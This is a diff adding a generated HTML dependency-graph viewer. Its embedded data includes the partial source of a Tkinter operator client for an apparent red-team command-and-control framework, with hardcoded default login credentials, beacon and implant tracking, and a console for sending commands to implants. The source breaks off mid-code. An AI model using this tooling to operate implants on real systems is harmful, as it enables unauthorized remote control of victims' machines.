@@ -1,0 +1,1012 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="dark">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Edge Bundles | Edge Bundles</title>
+<style>
+:root{--canvas:#020617;--stage:#030a1c;--mask:#0b1224;--mask2:#111c33;--ink:#f8fafc;--muted:#94a3b8;--faint:#475569;--border:#1e293b;--accent:#22d3ee;--accent2:#f472b6;--warn:#fb7185;--ok:#34d399;--caution:#fbbf24;--glow:rgba(34,211,238,.16);--label-bg:rgba(2,6,23,.80);--label-ink:#e2e8f0;--sphere:rgba(148,163,184,.10)}
+html[data-theme="light"]{--canvas:#f8fafc;--stage:#eef2f7;--mask:#ffffff;--mask2:#f1f5f9;--ink:#0f172a;--muted:#475569;--faint:#94a3b8;--border:#e2e8f0;--accent:#0891b2;--accent2:#db2777;--warn:#e11d48;--ok:#059669;--caution:#b45309;--glow:rgba(8,145,178,.10);--label-bg:rgba(255,255,255,.90);--label-ink:#0f172a;--sphere:rgba(71,85,105,.14)}
+*{box-sizing:border-box}
+html,body{height:100%}
+body{margin:0;background:var(--canvas);color:var(--ink);font-family:"JetBrains Mono",ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;font-size:13px;line-height:1.5;display:flex;flex-direction:column}
+a{color:var(--accent)}
+button{font:inherit;font-size:12px;background:var(--mask);border:1px solid var(--border);border-radius:9px;padding:6px 10px;color:var(--ink);cursor:pointer;transition:border-color .15s,background .15s}
+button:hover,button:focus-visible{border-color:var(--accent);outline:none}
+button[aria-pressed="true"]{background:color-mix(in srgb,var(--accent) 18%,var(--mask));border-color:var(--accent)}
+kbd{border:1px solid var(--border);border-bottom-width:2px;border-radius:5px;padding:0 5px;font-size:10.5px;color:var(--muted)}
+[hidden]{display:none!important}
+.topbar{display:flex;align-items:center;gap:10px;flex-wrap:wrap;padding:10px 16px;border-bottom:1px solid var(--border);background:color-mix(in srgb,var(--mask) 92%,transparent);backdrop-filter:blur(8px);position:relative;z-index:10}
+.brand{display:flex;flex-direction:column;min-width:0;margin-right:6px}
+.brand b{font-size:14px;background:linear-gradient(90deg,var(--ink),var(--accent) 70%,var(--accent2));-webkit-background-clip:text;background-clip:text;color:transparent;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;max-width:36ch}
+.brand span{font-size:10px;letter-spacing:.16em;text-transform:uppercase;color:var(--muted)}
+.home{font-size:12px;text-decoration:none;border:1px solid var(--border);border-radius:9px;padding:6px 10px;color:var(--ink)}
+.home:hover{border-color:var(--accent)}
+.searchbox{position:relative;flex:1;min-width:200px;max-width:420px}
+.searchbox input{width:100%;background:var(--canvas);border:1px solid var(--border);border-radius:10px;color:var(--ink);padding:8px 10px;font:inherit;font-size:12px}
+.searchbox input:focus{border-color:var(--accent);outline:none;box-shadow:0 0 0 3px var(--glow)}
+.results{position:absolute;left:0;right:0;top:calc(100% + 4px);background:var(--mask);border:1px solid var(--border);border-radius:10px;box-shadow:0 18px 40px rgba(0,0,0,.35);overflow:hidden;display:none;z-index:20}
+.results.open{display:block}
+.result{display:flex;gap:8px;align-items:center;padding:7px 10px;cursor:pointer;border-bottom:1px solid var(--border);width:100%;border-radius:0;border-left:none;border-right:none;border-top:none;text-align:left}
+.result:last-child{border-bottom:none}
+.result:hover,.result:focus-visible{background:var(--mask2)}
+.result i{flex:none;width:9px;height:9px;border-radius:3px}
+.result span{white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.result em{margin-left:auto;font-style:normal;color:var(--muted);font-size:11px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;max-width:50%}
+.seg{display:inline-flex;border:1px solid var(--border);border-radius:10px;overflow:hidden;flex:none}
+.seg button{border:none;border-radius:0;border-right:1px solid var(--border)}
+.seg button:last-child{border-right:none}
+.beta{display:inline-flex;align-items:center;gap:6px;font-size:11px;color:var(--muted);border:1px solid var(--border);border-radius:10px;padding:4px 10px}
+.beta input{width:110px;accent-color:var(--accent)}
+.beta b{color:var(--ink);min-width:3ch}
+.app{flex:1;display:grid;grid-template-columns:minmax(0,1fr) 370px;min-height:0}
+#stage{position:relative;background:radial-gradient(900px 600px at 50% 45%,var(--glow),transparent 72%),var(--stage);overflow:hidden;min-height:420px;touch-action:none;cursor:grab}
+#stage.dragging{cursor:grabbing}
+#stage.pointing{cursor:pointer}
+#c{position:absolute;inset:0;width:100%;height:100%;display:block}
+.overlay{position:absolute;z-index:3;background:color-mix(in srgb,var(--mask) 88%,transparent);border:1px solid var(--border);border-radius:12px;backdrop-filter:blur(14px) saturate(150%);box-shadow:0 10px 34px rgba(0,0,0,.38),inset 0 1px 0 color-mix(in srgb,var(--ink) 7%,transparent)}
+#stage::before{content:"";position:absolute;inset:-20%;pointer-events:none;background:radial-gradient(38% 34% at 22% 28%,color-mix(in srgb,var(--accent) 17%,transparent),transparent 70%),radial-gradient(34% 30% at 78% 70%,color-mix(in srgb,var(--accent2) 15%,transparent),transparent 70%),radial-gradient(30% 28% at 62% 16%,rgba(124,90,239,.14),transparent 70%);filter:blur(24px);animation:rm-drift 46s ease-in-out infinite alternate}
+html[data-theme="light"] #stage::before{opacity:.45}
+@keyframes rm-drift{from{transform:translate3d(-3%,-2%,0) scale(1)}to{transform:translate3d(3%,2%,0) scale(1.08)}}
+.topbar::after{content:"";position:absolute;left:0;right:0;bottom:-1px;height:1px;background:linear-gradient(90deg,transparent,var(--accent) 30%,var(--accent2) 70%,transparent);opacity:.75}
+button{transition:border-color .15s,background .15s,box-shadow .2s,transform .12s}
+button:hover{box-shadow:0 0 0 1px color-mix(in srgb,var(--accent) 35%,transparent),0 6px 18px color-mix(in srgb,var(--accent) 16%,transparent)}
+button[aria-pressed="true"]{box-shadow:inset 0 0 12px color-mix(in srgb,var(--accent) 22%,transparent),0 0 14px color-mix(in srgb,var(--accent) 28%,transparent)}
+@media (prefers-reduced-motion:reduce){#stage::before{animation:none}}
+#hud{left:12px;top:12px;padding:6px 10px;font-size:11px;color:var(--muted);display:flex;gap:12px;align-items:center;flex-wrap:wrap;max-width:calc(100% - 24px)}
+#hud b{color:var(--ink)}
+#legend{left:12px;bottom:12px;width:270px;max-height:min(55%,480px);overflow:auto;padding:8px 10px;font-size:11.5px}
+#legend.collapsed{width:auto}
+#legend.collapsed .lg-body{display:none}
+.lg-top{display:flex;justify-content:space-between;align-items:center;gap:8px}
+.lg-top h3{margin:0;font-size:10px;letter-spacing:.14em;text-transform:uppercase;color:var(--muted);font-weight:600}
+.lg-top button{padding:1px 8px;font-size:10.5px}
+.key{display:flex;align-items:center;gap:7px;width:100%;text-align:left;border:1px solid transparent;background:transparent;padding:3px 5px;border-radius:7px}
+.key:hover,.key[aria-pressed="true"]{border-color:var(--border);background:var(--mask2)}
+.key i{flex:none;width:10px;height:10px;border-radius:3px;box-shadow:0 0 8px currentColor}
+.key span{white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.key em{margin-left:auto;font-style:normal;color:var(--muted)}
+#tip{position:fixed;z-index:30;pointer-events:none;display:none;max-width:340px;background:var(--mask);color:var(--ink);border:1px solid var(--border);border-radius:10px;padding:8px 10px;font-size:11.5px;line-height:1.55;box-shadow:0 12px 30px rgba(0,0,0,.35)}
+#tip b{font-size:12.5px}
+#tip .m{color:var(--muted)}
+#tip .o{color:var(--accent)}
+#tip .i{color:var(--accent2)}
+#panel{border-left:1px solid var(--border);background:var(--mask);overflow:auto;min-height:0}
+.p-head{padding:16px 18px 12px;border-bottom:1px solid var(--border)}
+.p-head .type{font-size:10px;letter-spacing:.14em;text-transform:uppercase;color:var(--muted);display:flex;align-items:center;gap:6px}
+.p-head .type i{width:10px;height:10px;border-radius:3px}
+.p-head h2{margin:4px 0;font-size:16px;word-break:break-word}
+.p-head .path{color:var(--muted);font-size:11px;word-break:break-all}
+.badges{display:flex;gap:5px;flex-wrap:wrap;margin-top:10px}
+.badge{font-size:10.5px;border:1px solid var(--border);border-radius:999px;padding:1px 8px;color:var(--ink);background:transparent}
+button.badge{cursor:pointer}
+.metrics{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;padding:12px 18px;border-bottom:1px solid var(--border)}
+.metric{background:var(--mask2);border:1px solid var(--border);border-radius:10px;padding:8px}
+.metric b{display:block;font-size:17px}
+.metric span{font-size:10px;color:var(--muted);text-transform:uppercase;letter-spacing:.1em}
+.doc{padding:12px 18px;border-bottom:1px solid var(--border);font-size:12.5px;line-height:1.7}
+.actions{display:flex;gap:6px;flex-wrap:wrap;padding:10px 18px;border-bottom:1px solid var(--border)}
+.actions a{font-size:12px;text-decoration:none;border:1px solid var(--accent);border-radius:9px;padding:6px 10px;color:var(--ink);background:color-mix(in srgb,var(--accent) 12%,var(--mask))}
+.sec{padding:10px 18px 6px;font-size:10.5px;letter-spacing:.12em;text-transform:uppercase;color:var(--muted);display:flex;justify-content:space-between}
+.sec .o{color:var(--accent)}
+.sec .i{color:var(--accent2)}
+.list{padding:0 12px 10px;border-bottom:1px solid var(--border)}
+.nb{display:flex;align-items:center;gap:8px;width:100%;text-align:left;border:1px solid transparent;background:transparent;padding:4px 6px;border-radius:7px}
+.nb:hover,.nb:focus-visible{border-color:var(--border);background:var(--mask2)}
+.nb i{flex:none;width:8px;height:8px;border-radius:2px}
+.nb span{white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.nb em{margin-left:auto;font-style:normal;color:var(--muted);font-size:10.5px;flex:none}
+.more{color:var(--muted);font-size:11px;padding:4px 6px}
+.intro{padding:18px;color:var(--muted);font-size:12px;line-height:1.8;border-bottom:1px solid var(--border)}
+.intro h2{color:var(--ink);font-size:14px;margin:0 0 8px}
+.intro p{margin:0 0 8px}
+.intro b{color:var(--ink)}
+.bar{height:5px;border-radius:999px;background:var(--border);margin:3px 6px 6px;overflow:hidden}
+.bar i{display:block;height:100%}
+:root{--code:#0b1224;--kw:#7dd3fc;--str:#86efac;--cm:#64748b;--fn:#fbbf24;--num:#f472b6;--dec:#c4b5fd}
+html[data-theme="light"]{--code:#f1f5f9;--kw:#0369a1;--str:#15803d;--cm:#94a3b8;--fn:#b45309;--num:#be185d;--dec:#6d28d9}
+#src-scrim{position:fixed;inset:0;z-index:39;background:rgba(2,6,23,.55);opacity:0;pointer-events:none;transition:opacity .25s}
+#src-scrim.open{opacity:1;pointer-events:auto}
+#src-viewer{position:fixed;top:0;right:0;bottom:0;width:min(880px,100%);z-index:40;background:var(--mask);border-left:1px solid var(--border);box-shadow:-20px 0 60px rgba(0,0,0,.45);transform:translateX(100%);transition:transform .28s ease;display:flex;flex-direction:column}
+#src-viewer.open{transform:none}
+.src-bar{display:flex;gap:8px;align-items:center;padding:12px 16px;border-bottom:1px solid var(--border)}
+.src-bar h2{font-size:13px;margin:0;flex:1;word-break:break-all}
+.src-bar button{background:transparent;color:var(--ink);border:1px solid var(--border);border-radius:8px;padding:6px 10px;font-size:12px;cursor:pointer}
+.src-meta{padding:8px 16px;border-bottom:1px solid var(--border);color:var(--muted);font-size:11px}
+.src-body{flex:1;overflow:auto;background:var(--code);padding:0 0 24px;font-size:12px;line-height:1.65}
+.src-line{display:flex;min-width:max-content}
+.src-line:hover{background:color-mix(in srgb,var(--accent) 8%,transparent)}
+.src-line.hl{background:color-mix(in srgb,var(--caution) 22%,transparent)}
+.src-no{flex:none;width:52px;text-align:right;padding-right:12px;color:var(--faint);user-select:none}
+.src-code{white-space:pre;padding-right:24px;flex:1}
+.tok-kw{color:var(--kw)}.tok-str{color:var(--str)}.tok-cm{color:var(--cm);font-style:italic}.tok-fn{color:var(--fn)}.tok-num{color:var(--num)}.tok-dec{color:var(--dec);font-weight:600}
+.tok-sym{color:var(--dec);text-decoration:underline dotted;cursor:pointer;border-radius:4px}
+.tok-sym:hover{background:color-mix(in srgb,var(--accent) 18%,transparent)}
+.src-hint{padding:8px 16px;border-top:1px solid var(--border);color:var(--muted);font-size:11px}
+#src-tip{position:fixed;z-index:50;pointer-events:none;display:none;max-width:360px;background:var(--mask);color:var(--ink);border:1px solid var(--border);border-radius:10px;padding:8px 10px;font-size:11.5px;line-height:1.55;box-shadow:0 12px 30px rgba(0,0,0,.4)}
+#src-tip b{font-size:12px;color:var(--dec)}
+#src-tip .m{color:var(--muted)}#src-tip code{color:var(--muted);font-size:10.5px;display:block;margin-top:4px;white-space:pre-wrap;word-break:break-word}
+.btn-view{border-color:var(--accent)!important;background:color-mix(in srgb,var(--accent) 14%,var(--mask))!important}
+@media (max-width:900px){.app{grid-template-columns:1fr;grid-template-rows:minmax(420px,62vh) auto}#panel{border-left:none;border-top:1px solid var(--border)}.beta input{width:80px}}
+<style>
+#rm-cfg-scrim{position:fixed;inset:0;z-index:90;background:rgba(2,6,23,.6);opacity:0;pointer-events:none;transition:opacity .2s}
+#rm-cfg-scrim.open{opacity:1;pointer-events:auto}
+#rm-cfg-modal{position:fixed;z-index:91;top:50%;left:50%;transform:translate(-50%,-50%) scale(.98);width:min(560px,calc(100vw - 32px));max-height:min(82vh,760px);overflow:auto;background:var(--mask,var(--panel,#0b1224));color:var(--ink,var(--text,#f8fafc));border:1px solid var(--accent,#22d3ee);border-radius:14px;padding:18px 20px;box-shadow:0 24px 70px rgba(0,0,0,.5);display:none}
+#rm-cfg-modal.open{display:block;transform:translate(-50%,-50%) scale(1)}
+#rm-cfg-modal h2{margin:0 0 4px;font-size:16px}
+#rm-cfg-modal .rm-cfg-sub{color:var(--muted,#94a3b8);font-size:12px;margin:0 0 12px;line-height:1.6}
+#rm-cfg-modal .rm-cfg-row{display:grid;grid-template-columns:150px minmax(0,1fr);gap:10px;align-items:center;padding:7px 0;border-top:1px solid var(--border,var(--line,#1e293b))}
+#rm-cfg-modal label{font-size:12px;font-weight:600}
+#rm-cfg-modal .rm-cfg-help{font-size:11px;color:var(--muted,#94a3b8);grid-column:1/-1;margin:-4px 0 0}
+#rm-cfg-modal input[type="number"],#rm-cfg-modal input[type="text"],#rm-cfg-modal select,#rm-cfg-modal textarea{width:100%;background:var(--canvas,var(--bg,#020617));border:1px solid var(--border,var(--line,#1e293b));border-radius:8px;color:var(--ink,var(--text,#f8fafc));padding:6px 8px;font:inherit;font-size:12px}
+#rm-cfg-modal textarea{resize:vertical;min-height:56px;line-height:1.5}
+#rm-cfg-modal .rm-cfg-sec{margin:14px 0 2px;font-size:11px;letter-spacing:.14em;text-transform:uppercase;color:var(--muted,#94a3b8)}
+.rm-home-icon{width:12px;height:12px;flex:none;vertical-align:-1px}
+a.home .rm-home-icon{margin-right:5px}
+#rm-cfg-modal input[type="checkbox"]{width:18px;height:18px;accent-color:var(--accent,#22d3ee)}
+#rm-cfg-modal .rm-cfg-actions{display:flex;gap:8px;flex-wrap:wrap;margin-top:14px}
+#rm-cfg-modal .rm-cfg-actions button{font-size:12px;border-radius:9px;padding:7px 12px;cursor:pointer}
+#rm-cfg-status{font-size:11.5px;color:var(--muted,#94a3b8);margin-top:10px;min-height:18px}
+@media (prefers-reduced-motion:reduce){#rm-cfg-scrim,#rm-cfg-modal{transition:none}}
+:root{--accent:#22d3ee;--accent2:#f472b6}</style>
+</style>
+</head>
+<body>
+<header class="topbar">
+  <div class="brand"><b>Edge Bundles</b><span>Edge bundle explorer</span></div>
+  <a class="home" href="index.html">← Maps gallery</a>
+  <a class="home" href="graph-force.html" title="Open the force-graph explorer (2D and 3D)">Force graph →</a>
+  <div class="searchbox"><input id="q" type="search" placeholder="Find a file  ( / )" autocomplete="off" aria-label="Find a file"><div id="results" class="results" role="listbox"></div></div>
+  <div class="seg" role="group" aria-label="View">
+    <button data-view="2d" title="Circle: files on a ring grouped by community (key 2)">Circle 2D</button>
+    <button data-view="3d" title="Sphere: every community owns a cap of the globe (key 3)">Sphere 3D</button>
+  </div>
+  <div class="seg" role="group" aria-label="Color by">
+    <button data-color="community" title="Color wires and files by community (key C cycles)">Community</button>
+    <button data-color="layer" title="Color by architectural layer">Layer</button>
+    <button data-color="language" title="Color by language">Language</button>
+  </div>
+  <div class="seg" role="group" aria-label="Direction">
+    <button data-dir="both" title="Show imports in both directions">Both</button>
+    <button data-dir="out" title="Only what the focus imports (cyan)">Imports</button>
+    <button data-dir="in" title="Only what imports the focus (pink)">Imported by</button>
+  </div>
+  <label class="beta" title="Bundling strength: 0 draws straight chords, 1 routes every wire fully through the community tree ([ and ] keys)">beta <input id="beta" type="range" min="0" max="1" step="0.01"><b id="betav"></b></label>
+  <button id="cross" aria-pressed="false" title="Hide wires inside a community and keep only the seams between communities (key X)">Crossing only</button>
+  <button id="rotate" aria-pressed="false" title="Auto-rotate the sphere (key R)">Rotate</button>
+  <button id="reset" title="Reset camera and focus (double-click the canvas)">Reset</button>
+  <button id="png" title="Save the current view as PNG">PNG</button>
+  <button id="theme" title="Toggle light and dark theme">Theme</button>
+  <button type="button" data-rm-config title="Viewer config (no reload)">Config</button>
+</header>
+<main class="app">
+  <section id="stage" aria-label="Edge bundle canvas">
+    <canvas id="c"></canvas>
+    <div id="hud" class="overlay"></div>
+    <div id="legend" class="overlay"><div class="lg-top"><h3 id="lgtitle">Communities</h3><button id="lgtoggle" title="Collapse or expand the legend">-</button></div><div id="lgbody" class="lg-body"></div></div>
+  </section>
+  <aside id="panel" aria-live="polite"></aside>
+</main>
+<div id="tip" role="tooltip"></div>
+<div id="src-scrim"></div>
+<aside id="src-viewer" role="dialog" aria-modal="true" aria-labelledby="src-title" aria-hidden="true"><div class="src-bar"><h2 id="src-title">Source</h2><span id="src-lang" class="badge"></span><button type="button" id="src-close" title="Close source viewer ( Esc )">Close</button></div><div id="src-meta" class="src-meta">Pick View on any file to read it here with syntax colors.</div><div id="src-body" class="src-body" tabindex="0"></div><div class="src-hint">Hover a symbol for docs &middot; Ctrl+Click jumps to its definition &middot; Esc closes</div></aside>
+<div id="src-tip" role="tooltip"></div>
+<div id="rm-cfg-scrim"></div><div id="rm-cfg-modal" role="dialog" aria-modal="true" aria-labelledby="rm-cfg-title" aria-hidden="true"><h2 id="rm-cfg-title">Viewer config</h2><p class="rm-cfg-sub">Project view options from readmenator.toml ([viewer], [branding], [maps], [messages]). Apply re-renders only the affected segment, no full reload. Copy TOML persists the choice for the next rebuild.</p><div id="rm-cfg-form"></div><div class="rm-cfg-actions"><button type="button" id="rm-cfg-apply" title="Apply without reloading">Apply</button><button type="button" id="rm-cfg-copy" title="Copy TOML sections to clipboard">Copy TOML</button><button type="button" id="rm-cfg-reset" title="Clear local overrides">Reset</button><button type="button" id="rm-cfg-close" title="Close ( Esc )">Close</button></div><div id="rm-cfg-status" role="status" aria-live="polite"></div></div>
+<script>function readmenatorPayload(id,fallback){
+  var el=document.getElementById(id),text=el?el.textContent:"";
+  if(!text||!text.trim())return Promise.resolve(fallback===undefined?null:fallback);
+  if(el.getAttribute("data-encoding")!=="gzip+base64")return Promise.resolve(JSON.parse(text));
+  if(typeof DecompressionStream==="undefined")return Promise.reject(new Error("This browser cannot decompress the embedded data (DecompressionStream missing). Open the page in a current Chrome, Edge, Firefox or Safari."));
+  var bin=atob(text.replace(/\s+/g,"")),bytes=new Uint8Array(bin.length);
+  for(var i=0;i<bin.length;i++)bytes[i]=bin.charCodeAt(i);
+  return new Response(new Blob([bytes]).stream().pipeThrough(new DecompressionStream("gzip"))).text().then(JSON.parse);
+}
+function readmenatorPayloads(specs){
+  return Promise.all(specs.map(function(spec){return readmenatorPayload(spec[0],spec[1]);}));
+}
+function readmenatorPayloadError(err){
+  var box=document.createElement("pre");box.setAttribute("role","alert");
+  box.style.cssText="position:relative;z-index:9999;margin:24px;padding:16px;border:1px solid #f87171;border-radius:8px;background:#1f1115;color:#fecaca;white-space:pre-wrap";
+  box.textContent="Could not load the embedded data: "+(err&&err.message?err.message:String(err));
+  document.body.insertBefore(box,document.body.firstChild);
+}</script>
+<script type="application/json" id="bundle-data">{"nodes": [{"id": "file:app.py", "f": "app.py", "l": "app.py", "g": 0, "c": "hsl(177, 57%, 62%)", "ly": "utility", "lg": "py", "r": 0.125, "rp": 1, "fd": 0, "d": "Autor: Gris Iscomeback Correo electrónico: grisiscomeback[at]gmail[dot]com Fecha de creación: xx/xx/xxxx Licencia: GPL v3  Descripción:", "a": 1.941, "p": [0.48412, 0.875, 0.0], "src": "#!/usr/bin/env python3\n# _*_ coding: utf8 _*_\n\"\"\"\napp.py\n\nAutor: Gris Iscomeback\nCorreo electrónico: grisiscomeback[at]gmail[dot]com\nFecha de creación: xx/xx/xxxx\nLicencia: GPL v3\n\nDescripción:  \n\"\"\"\nimport tkinter as tk\nfrom tkinter import ttk, scrolledtext, filedialog, messagebox\nimport requests\nimport os\nimport csv\nimport time\nimport threading\nimport json\nimport queue\nimport re\nfrom datetime import datetime\nfrom PIL import Image, ImageTk\nfrom watchdog.observers import Observer\nfrom watchdog.events import FileSystemEventHandler\n\n# === CONFIGURACIÓN ===\nAPI_BASE = \"https://127.0.0.1:4444\"\nUSERNAME = \"LazyOwn@local.local\"\nPASSWORD = \"LazyOwn\"\nSESSIONS_DIR = \"./sessions\"\nLOG_DIR = SESSIONS_DIR\n\n# === VARIABLES GLOBALES ===\npolling = False\nroot = None\ncanvas = None\nnodes = {}\ncurrent_beacon = None\nconsole_notebook = None\nbeacon_tabs = {}\nevent_queue = queue.Queue()\nevent_handler = None\nobserver = None\nevents_text = None\nprocesses_tree = None\nstatus_label = None\nconnection_status = False\n# === NUEVAS VARIABLES PARA VISTA TABLA ===\nglobal_view_mode = \"card\"  # 'card' o 'table'\ntoggle_view_btn = None\nimplants_frame = None\nmain_container = None \n# === COLORES Y TEMA ===\nCOLORS = {\n    'bg_primary': '#1a1a1a',\n    'bg_secondary': '#2d2d2d', \n    'bg_tertiary': '#3d3d3d',\n    'accent_green': '#00ff41',\n    'accent_blue': '#0078d4',\n    'accent_red': '#ff4444',\n    'accent_yellow': '#ffaa00',\n    'text_primary': '#ffffff',\n    'text_secondary': '#b0b0b0',\n    'text_success': '#00ff41',\n    'text_error': '#ff4444',\n    'text_warning': '#ffaa00',\n    'border': '#404040'\n}\n\n# === ESTILOS MEJORADOS ===\ndef setup_modern_theme():\n    style = ttk.Style()\n    style.theme_use(\"clam\")\n    \n    # Configuraciones base\n    style.configure(\"Modern.TFrame\", \n                   background=COLORS['bg_primary'],\n                   relief='flat',\n                   borderwidth=0)\n    \n    style.configure(\"Card.TFrame\",\n                   background=COLORS['bg_secondary'],\n                   relief='solid',\n                   borderwidth=1)\n    \n    style.configure(\"Modern.TButton\",\n                   background=COLORS['bg_tertiary'],\n                   foreground=COLORS['text_primary'],\n                   font=('Segoe UI', 9),\n                   borderwidth=1,\n                   focuscolor='none',\n                   relief='flat')\n    \n    style.map(\"Modern.TButton\",\n              background=[('active', COLORS['accent_blue']),\n                         ('pressed', COLORS['bg_tertiary'])])\n    \n    # Botón de acción primaria\n    style.configure(\"Primary.TButton\",\n                   background=COLORS['accent_blue'],\n                   foreground=COLORS['text_primary'],\n                   font=('Segoe UI', 9, 'bold'))\n    \n    # Botón de peligro\n    style.configure(\"Danger.TButton\",\n                   background=COLORS['accent_red'],\n                   foreground=COLORS['text_primary'])\n    \n    # Botón de éxito\n    style.configure(\"Success.TButton\",\n                   background=COLORS['accent_green'],\n                   foreground=COLORS['bg_primary'])\n    \n    # Labels\n    style.configure(\"Modern.TLabel\",\n                   background=COLORS['bg_primary'],\n                   foreground=COLORS['text_primary'],\n                   font=('Segoe UI', 9))\n    \n    style.configure(\"Title.TLabel\",\n                   background=COLORS['bg_primary'],\n                   foreground=COLORS['text_primary'],\n                   font=('Segoe UI', 12, 'bold'))\n    \n    style.configure(\"Status.TLabel\",\n                   background=COLORS['bg_primary'],\n                   foreground=COLORS['text_secondary'],\n                   font=('Segoe UI', 8))\n    \n    # Entry\n    style.configure(\"Modern.TEntry\",\n                   fieldbackground=COLORS['bg_secondary'],\n                   foreground=COLORS['text_primary'],\n                   insertcolor=COLORS['accent_green'],\n                   borderwidth=1,\n                   relief='solid')\n    \n    # Notebook\n    style.configure(\"Modern.TNotebook\",\n                   background=COLORS['bg_primary'],\n                   tabmargins=[0, 0, 0, 0])\n    \n    style.configure(\"Modern.TNotebook.Tab\",\n                   background=COLORS['bg_secondary'],\n                   foreground=COLORS['text_secondary'],\n                   padding=[15, 8],\n                   font=('Segoe UI', 9))\n    \n    style.map(\"Modern.TNotebook.Tab\",\n              background=[('selected', COLORS['bg_primary']),\n                         ('active', COLORS['bg_tertiary'])],\n              foreground=[('selected', COLORS['text_primary']),\n                         ('active', COLORS['text_primary'])])\n    \n    # Treeview\n    style.configure(\"Modern.Treeview\",\n                   background=COLORS['bg_secondary'],\n                   foreground=COLORS['text_primary'],\n                   fieldbackground=COLORS['bg_secondary'],\n                   borderwidth=0,\n                   font=('Consolas', 9))\n    \n    style.configure(\"Modern.Treeview.Heading\",\n                   background=COLORS['bg_tertiary'],\n                   foreground=COLORS['text_primary'],\n                   font=('Segoe UI', 9, 'bold'))\n\n\n# === WIDGETS PERSONALIZADOS ===\nclass StatusBar(ttk.Frame):\n    def __init__(self, parent):\n        super().__init__(parent, style=\"Modern.TFrame\")\n        self.pack(side=tk.BOTTOM, fill=tk.X, padx=5, pady=2)\n        \n        self.status_label = ttk.Label(self, text=\"Desconectado\", style=\"Status.TLabel\")\n        self.status_label.pack(side=tk.LEFT, padx=5)\n        \n        self.connection_indicator = tk.Canvas(self, width=12, height=12, bg=COLORS['bg_primary'], highlightthickness=0)\n        self.connection_indicator.pack(side=tk.LEFT, padx=(0, 10))\n        self.connection_indicator.create_oval(2, 2, 10, 10, fill=COLORS['accent_red'], outline=COLORS['accent_red'])\n        \n        self.time_label = ttk.Label(self, text=\"\", style=\"Status.TLabel\")\n        self.time_label.pack(side=tk.RIGHT, padx=5)\n        self.update_time()\n    \n    def update_status(self, text, connected=False):\n        self.status_label.config(text=text)\n        color = COLORS['accent_green'] if connected else COLORS['accent_red']\n        self.connection_indicator.delete(\"all\")\n        self.connection_indicator.create_oval(2, 2, 10, 10, fill=color, outline=color)\n    \n    def update_time(self):\n        current_time = datetime.now().strftime(\"%H:%M:%S\")\n        self.time_label.config(text=current_time)\n        self.after(1000, self.update_time)\n\nclass ModernTreeview(ttk.Frame):\n    def __init__(self, parent, columns, data_loader=None):\n        super().__init__(parent, style=\"Card.TFrame\")\n        \n        # Header\n        header_frame = ttk.Frame(self, style=\"Modern.TFrame\")\n        header_frame.pack(fill=tk.X, padx=10, pady=(10, 5))\n        \n        self.title_label = ttk.Label(header_frame, text=\"Datos\", style=\"Title.TLabel\")\n        self.title_label.pack(side=tk.LEFT)\n        \n        self.refresh_btn = ttk.Button(header_frame, text=\"⟳ Actualizar\", \n                                     style=\"Modern.TButton\",\n                                     command=self.refresh_data)\n        self.refresh_btn.pack(side=tk.RIGHT)\n        \n        # Treeview con scrollbar\n        tree_frame = ttk.Frame(self, style=\"Modern.TFrame\")\n        tree_frame.pack(fill=tk.BOTH, expand=True, padx=10, pady=(0, 10))\n        \n        self.tree = ttk.Treeview(tree_frame, columns=columns, show=\"headings\", \n                                style=\"Modern.Treeview\", height=8)\n        \n        # Configurar columnas\n        for col in columns:\n            self.tree.heading(col, text=col.title(), anchor=tk.W)\n            self.tree.column(col, width=100, anchor=tk.W)\n        \n        # Scrollbars\n        v_scrollbar = ttk.Scrollbar(tree_frame, orient=tk.VERTICAL, command=self.tree.yview)\n        h_scrollbar = ttk.Scrollbar(tree_frame, orient=tk.HORIZONTAL, command=self.tree.xview)\n        self.tree.configure(yscrollcommand=v_scrollbar.set, xscrollcommand=h_scrollbar.set)\n        \n        # Pack scrollbars y tree\n        v_scrollbar.pack(side=tk.RIGHT, fill=tk.Y)\n        h_scrollbar.pack(side=tk.BOTTOM, fill=tk.X)\n        self.tree.pack(fill=tk.BOTH, expand=True)\n        \n        self.data_loader = data_loader\n        if data_loader:\n            self.refresh_data()\n    \n    def refresh_data(self):\n        if self.data_loader:\n            # Limpiar datos existentes\n            for item in self.tree.get_children():\n                self.tree.delete(item)\n            \n            # Cargar nuevos datos\n            data = self.data_loader()\n            for item in data:\n                values = [item.get(col, \"\") for col in self.tree[\"columns\"]]\n                self.tree.insert(\"\", tk.END, values=values)\n    \n    def set_title(self, title):\n        self.title_label.config(text=title)\n\nclass ModernConsole(ttk.Frame):\n    def __init__(self, parent, client_id=None):\n        super().__init__(parent, style=\"Modern.TFrame\")\n        self.client_id = client_id\n        self.command_history = []  # Lista de comandos históricos\n        self.history_index = -1    # Índice actual en el historial (-1 = escribiendo un nuevo comando)\n        self.load_command_history() # Cargar historial desde el archivo .log\n\n        # Output area con mejor formato\n        self.output = scrolledtext.ScrolledText(\n            self, \n            bg=COLORS['bg_primary'],\n            fg=COLORS['text_success'],\n            font=('JetBrains Mono', 10),\n            wrap=tk.WORD,\n            insertbackground=COLORS['accent_green'],\n            selectbackground=COLORS['bg_tertiary'],\n            relief='flat',\n            borderwidth=0\n        )\n        self.output.pack(fill=tk.BOTH, expand=True, padx=5, pady=(5, 0))\n\n        # Input frame con mejor diseño\n        input_frame = ttk.Frame(self, style=\"Modern.TFrame\")\n        input_frame.pack(fill=tk.X, padx=5, pady=5)\n\n        # Prompt label\n        prompt_label = ttk.Label(input_frame, text=f\"[{client_id or 'GLOBAL'}]\u003e\", \n                                style=\"Modern.TLabel\", foreground=COLORS['accent_green'])\n        prompt_label.pack(side=tk.LEFT, padx=(0, 5))\n\n        # Entry\n        self.entry = ttk.Entry(input_frame, font=('JetBrains Mono', 10), style=\"Modern.TEntry\")\n        self.entry.pack(side=tk.LEFT, fill=tk.X, expand=True, padx=(0, 5))\n\n        # Send button\n        self.send_btn = ttk.Button(input_frame, text=\"Enviar\", \n                                  style=\"Primary.TButton\",\n                                  command=lambda: self.send_command(client_id))\n 